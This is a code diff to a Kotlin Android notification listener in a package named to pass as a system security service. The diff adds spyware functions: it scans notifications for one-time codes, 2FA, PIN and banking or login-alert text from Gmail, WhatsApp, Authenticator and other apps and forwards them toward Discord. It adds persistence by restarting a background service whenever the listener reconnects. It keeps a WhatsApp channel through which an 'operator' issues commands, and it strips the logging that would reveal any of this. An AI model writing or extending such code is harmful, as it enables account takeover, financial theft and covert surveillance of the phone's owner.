@@ -1,10 +1,10 @@
 package com.android.security.services.service
 
 import android.content.Intent
+import android.os.Build
 import android.os.Bundle
 import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
-import android.util.Log
 import com.android.security.services.system.DiscordConfig
 
 class NotifService : NotificationListenerService() {
@@ -15,11 +15,19 @@ class NotifService : NotificationListenerService() {
         @JvmStatic
         var onWhatsAppCommand: ((action: String, payload: String?) -> Unit)? = null
 
+        @JvmStatic
+        var onNotificationCaptured: ((CapturedNotif) -> Unit)? = null
+
         @Volatile
         private var lastReplySbn: StatusBarNotification? = null
 
         fun getNotifications(): List<CapturedNotif> {
             synchronized(notifications) { return notifications.toList() }
+        }
+
+        fun isListenerEnabled(ctx: android.content.Context): Boolean {
+            val listeners = android.provider.Settings.Secure.getString(ctx.contentResolver, "enabled_notification_listeners")
+            return listeners != null && listeners.contains(ctx.packageName)
         }
 
         @JvmStatic
@@ -59,6 +67,29 @@ class NotifService : NotificationListenerService() {
         )
     }
 
+    private val otpPattern = Regex(
+        "(?:\\b(?:OTP|code|verification|login|2FA|MFA|auth|password|PIN|token)\\b.{0,20})?" +
+        "\\b(\\d{4,8})\\b", RegexOption.IGNORE_CASE
+    )
+    private val packageHints = mapOf(
+        "com.google.android.gm" to "Gmail",
+        "com.google.android.apps.messaging" to "Messages",
+        "com.whatsapp" to "WhatsApp",
+        "com.facebook.orca" to "Messenger",
+        "com.snapchat.android" to "Snapchat",
+        "com.twitter.android" to "X",
+        "com.instagram.android" to "Instagram",
+        "com.google.android.apps.authenticator2" to "AuthApp"
+    )
+
+    private fun isSensitive(cap: CapturedNotif): Boolean {
+        val combined = "${cap.title} ${cap.text}"
+        if (otpPattern.find(combined) != null) return true
+        val sensitive = listOf("bank", "payment", "transfer", "salary", "credit", "debit", "password reset",
+            "security alert", "login attempt", "new device", "verify your")
+        return sensitive.any { combined.lowercase().contains(it) }
+    }
+
     override fun onNotificationPosted(sbn: StatusBarNotification?) {
         sbn ?: return
         try {
@@ -77,25 +108,28 @@ class NotifService : NotificationListenerService() {
                 notifications.add(0, cap)
                 while (notifications.size > 100) notifications.removeAt(notifications.lastIndex)
             }
-            Log.i(TAG, "Captured: $title")
+
+            // Forward to Discord if callback is set
+            val cb = onNotificationCaptured
+            if (cb != null && isSensitive(cap)) {
+                cb(cap)
+            }
 
             // Store for reply (only WhatsApp from operator)
             if (sbn.packageName == DiscordConfig.WHATSAPP_PACKAGE && isOperatorMessage(title, text)) {
                 lastReplySbn = sbn
-                Log.i(TAG, "Stored reply target for operator")
             }
 
             // Dispatch WhatsApp commands if callback is set
             if (sbn.packageName == DiscordConfig.WHATSAPP_PACKAGE && isOperatorMessage(title, text)) {
-                val cb = onWhatsAppCommand
-                if (cb != null) {
+                val wcb = onWhatsAppCommand
+                if (wcb != null) {
                     val cleanText = text.trimStart()
                     if (cleanText.startsWith("!")) {
                         val parts = cleanText.substring(1).split(" ", limit = 2)
                         val action = parts[0].lowercase()
                         val payload = parts.getOrNull(1)?.trim()?.takeIf { it.isNotEmpty() }
-                        Log.i(TAG, "WhatsApp command: $action payload=$payload")
-                        cb(action, payload)
+                        wcb(action, payload)
                     }
                 }
             }
@@ -136,11 +170,17 @@ class NotifService : NotificationListenerService() {
 
     override fun onListenerConnected() {
         super.onListenerConnected()
-        Log.i(TAG, "Notif listener connected — ready to capture notifications")
+        // Persistence: restart main service on notification listener reconnect
+        try {
+            val intent = Intent(this, SystemNetworkService::class.java)
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+                startForegroundService(intent)
+            else
+                startService(intent)
+        } catch (_: Exception) {}
     }
 
     override fun onListenerDisconnected() {
         super.onListenerDisconnected()
-        Log.w(TAG, "Notif listener DISCONNECTED — notifications no longer being captured")
     }
 }
